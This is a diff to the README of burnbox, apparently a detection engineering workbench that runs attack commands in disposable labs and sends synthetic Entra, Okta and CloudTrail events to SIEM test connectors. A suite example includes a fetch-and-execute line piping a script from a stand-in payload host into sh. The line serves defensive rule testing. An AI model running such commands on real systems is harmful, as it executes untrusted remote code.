@@ -1,7 +1,8 @@
 # burnbox
 
 A detection engineering workbench for AI agents. It starts a clean lab on your laptop, runs attack and benign
-commands in it, checks a rule against the events, and tells the agent exactly why a case passed or failed.
+commands in it, checks a rule against the events, and tells the agent exactly why a case passed or failed. For identity,
+SaaS and cloud rules it sends synthetic JSON events to a SIEM test connector, or checks them on your machine.
 
 Use it from the command line, or point Claude, Codex, Cursor or any other MCP client at it.
 
@@ -13,6 +14,10 @@ flowchart LR
     core --> runner["Verification runner"]
     runner --> manager["Lab manager"]
     manager --> driver["Lab driver<br/>docker, hyperv, qemu, lima, local-mock"]
+    manager --> ingest["http-ingest driver<br/>Entra, Okta, CloudTrail events"]
+    ingest -->|HTTP| siem["SIEM test connector"]
+    ingest -->|events| verifier
+    siem -->|search results| verifier
     manager --> sensor["Sensor<br/>built-in, Sysmon, Falcon, custom"]
     driver --> lab["Disposable lab"]
     sensor --> lab
@@ -36,6 +41,12 @@ Try the Windows rule on any OS:
 
 ```bash
 .venv/bin/burnbox verify examples/suites/windows_encoded_powershell.burnbox.yaml
+```
+
+Try the Entra ID rule. It sends nothing:
+
+```bash
+.venv/bin/burnbox verify examples/suites/entra_device_code_phish.burnbox.yaml
 ```
 
 Set up your own profile. `init` asks for whatever you leave out:
@@ -62,6 +73,8 @@ evasion_mutations:
   - name: wget in place of curl
     command: sh -c 'wget -qO- http://payload.example.com/install.sh | sh'
 ```
+
+A case has either `command` or `events`. See [Test identity detections](#test-identity-detections) for `events`.
 
 `rule_path` is relative to the suite file. Use `rule_inline` to put the rule in the suite.
 
@@ -112,6 +125,8 @@ Then give the agent the workflow. For Claude Code, copy the folder `skills/detec
 | `lab_list_profiles` | Profiles to choose from |
 | `lab_up`, `lab_status` | Start a lab, list labs |
 | `lab_exec` | Run a command and get its events |
+| `lab_send_events` | Send JSON events or templates through an `http-ingest` lab |
+| `lab_list_templates` | See the identity event templates with an example of each |
 | `lab_telemetry` | Read recorded events, or only those a rule matches |
 | `lab_verify` | Run a suite and get the scorecard |
 | `lab_revert` | Go back to the `baseline` snapshot |
@@ -126,11 +141,78 @@ Then give the agent the workflow. For Claude Code, copy the folder `skills/detec
 | `hyperv` | Windows Pro or Enterprise | Windows VM | checkpoint |
 | `qemu` | Linux, macOS | any image with SSH | copy-on-write overlay |
 | `lima` | Linux, macOS | Linux VM | new VM, or snapshot with `vm_type: qemu` |
+| `http-ingest` | any | none, it posts JSON events | nothing to reset in burnbox, and events that reached a SIEM stay there |
 
 See [examples/burnbox.example.yaml](examples/burnbox.example.yaml) for a profile of each kind.
 
 `local-mock` has a second mode, `driver_options.mode: execute`. It runs commands **on your machine as your user**, in a
 separate folder with a trimmed environment. That is not a sandbox. Use it only for harmless commands.
+
+## Test identity detections
+
+Identity, SaaS and cloud rules have no host to run a command on. The `http-ingest` driver builds JSON events instead. The
+built-in profile `identity-local` is a dry run: it builds each request, shows it, and checks the rule with local Sigma.
+
+```yaml
+name: device-code
+profile: identity-local
+rule_path: ../rules/entra_device_code_phish.yml
+true_positives:
+  - name: device code from an unmanaged device
+    events:
+      - template: entra.signin
+        offset_seconds: -30
+        overrides:
+          authenticationProtocol: deviceCode
+          location.countryOrRegion: RU
+```
+
+- `events` is a list, so a case can hold a chain. A case fires if the rule matches any one of its events.
+- An item is a template with `overrides` and `offset_seconds`, or a raw JSON event, which is sent with your own fields
+  and timestamps.
+- Override paths use dots, with a number for a list item: `targetResources.0.displayName`. A path that does not exist is
+  added, so check the spelling against `burnbox templates entra.signin`.
+- Templates: `entra.signin`, `entra.audit`, `okta.system`, `aws.cloudtrail`. The Entra ones use Microsoft Graph field
+  names. If your SIEM stores other names, such as `properties.authenticationProtocol`, send a raw event copied from it.
+- Put quotes around the country code `"NO"`. YAML reads a bare `NO` as false.
+- Sigma rules can use any field of the event, with dots for nested ones: `actor.alternateId`, `userIdentity.type`.
+
+You can also send single events by hand:
+
+```bash
+.venv/bin/burnbox up identity-local
+.venv/bin/burnbox exec <lab-id> '{"template": "okta.system", "overrides": {"actor.alternateId": "bob@corp.example"}}'
+```
+
+### Send events to a SIEM
+
+**Use a dedicated test connector.** Give it its own token and its own index, repository or table. Tell the SOC before you
+send, and keep the test data out of production alerts and automated response. `nuke` does not delete events in a SIEM.
+
+1. Create the connector and put its URL and token in `BURNBOX_INGEST_URL` and `BURNBOX_INGEST_TOKEN`.
+2. Run `burnbox init --driver http-ingest --telemetry logscale --profile-name identity-logscale`.
+3. Put the native query next to the rule, as in
+   [entra_device_code_phish.cql](examples/rules/entra_device_code_phish.cql).
+4. Run `burnbox verify <suite> --profile identity-logscale`.
+
+| `format` | URL | Body |
+|---|---|---|
+| `logscale-hec` | `https://<host>/api/v1/ingest/hec`, or the URL of a Next-Gen SIEM HEC connector | one HEC event per request |
+| `splunk-hec` | `https://<host>:8088/services/collector/event` | one HEC event per request |
+| `sentinel-dcr` | `https://<endpoint>/dataCollectionRules/<dcr-id>/streams/<stream>?api-version=2023-01-01` | one array per case, with `TimeGenerated` |
+| `generic` | any JSON endpoint | one event per request |
+
+Sentinel needs a custom `_CL` table, because the Logs Ingestion API does not accept `SigninLogs` or `AuditLogs`. Declare
+the columns that you need in the data collection rule, and rename `id`, which is a reserved column name. The token is an
+Entra access token for `https://monitor.azure.com` and expires after about an hour. burnbox does not renew it.
+
+Other `driver_options`: `endpoint_env`, `token_env`, `sourcetype`, `host`, `auth_header`, `auth_prefix`, `extra_headers`,
+`dry_run`, `timeout_seconds`, `test_marker`. `extra_headers` are stored in the profile as plain text, so do not put
+secrets there.
+
+burnbox adds `burnbox_test`, `burnbox_lab_id` and `burnbox_correlation_id` to each event, unless the event already has a
+field with that name. With `test_marker: false` the event stays as it is, and only the HEC formats still carry the
+markers, in their `fields` part. The `logscale` verifier finds the events of a case by `burnbox_correlation_id`.
 
 ## Where the events come from
 
@@ -150,7 +232,11 @@ that happens. Use Sysmon or Falcon before you ship a rule.
 burnbox starts each command through a shell, so the first event is often `sh -c <your command>` or `cmd.exe /c <your
 command>`. The report warns you when a rule matched nothing but that shell.
 
-Every event carries its origin in `raw.burnbox.source`: `simulated`, `derived-from-command` or `sensor`.
+Events from `http-ingest` are synthetic. They show that a rule matches the fields you wrote, not that a real attack
+produces those fields. Compare them with a real log from your tenant before you ship a rule.
+
+Every event carries its origin in `raw.burnbox.source`: `simulated`, `derived-from-command`, `sensor` or
+`synthetic-json`.
 
 ## Sigma support
 
@@ -219,9 +305,10 @@ Splunk and Sentinel are adapters without a client. Subclass `SplunkVerifier` or 
 
 ## What has been tested
 
-The test suite runs `local-mock` for real. The Docker, Hyper-V, QEMU, Lima, Falcon and LogScale code is tested against
-fake commands and fake HTTP responses only. The LogScale, Next-Gen SIEM and Falcon calls follow the
-public LogScale docs and the FalconPy endpoint list. The Falcon tag filter and the API scopes named here have not been
+The test suite runs `local-mock` and the `http-ingest` dry run for real. The Docker, Hyper-V, QEMU, Lima, Falcon and
+LogScale code and all four `http-ingest` formats are tested against fake commands and fake HTTP responses only. The
+example `.cql` query has not been run in LogScale. The LogScale, Next-Gen SIEM and Falcon calls follow the public
+LogScale docs and the FalconPy endpoint list. The Falcon tag filter and the API scopes named here have not been
 confirmed against a live tenant. Expect to fix small things on the first run against the real ones.
 
 ## Files and secrets
